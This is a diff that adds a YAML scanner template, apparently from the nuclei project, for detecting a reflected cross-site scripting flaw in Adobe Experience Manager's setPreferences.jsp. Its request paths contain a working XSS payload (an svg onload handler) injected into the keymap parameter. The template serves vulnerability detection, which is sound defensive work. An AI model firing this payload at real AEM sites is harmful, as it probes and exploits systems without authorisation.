@@ -1,0 +1,37 @@
+id: aem-setpreferences-xss
+name: Adobe Experience Manager - Cross-Site Scripting
+author: zinminphy0,dhiyaneshDK
+severity: high
+description: Adobe Experience Manager contains a cross-site scripting vulnerability via setPreferences.
+tags:
+- aem
+- xss
+- misconfig
+- vuln
+- nuclei
+references:
+- https://www.youtube.com/watch?v=VwLSUHNhrOw&t=142s
+- https://github.com/projectdiscovery/nuclei-templates/issues/3225
+- https://twitter.com/zin_min_phyo/status/1465394815042916352
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /crx/de/setPreferences.jsp;%0A.html?language=en&keymap=<svg/onload=confirm(document.domain);>//a
+  - /content/crx/de/setPreferences.jsp;%0A.html?language=en&keymap=<svg/onload=confirm(document.domain);>//a
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <svg/onload=confirm(document.domain);>
+    - A JSONObject text must begin with
+  - type: status
+    status:
+    - 400
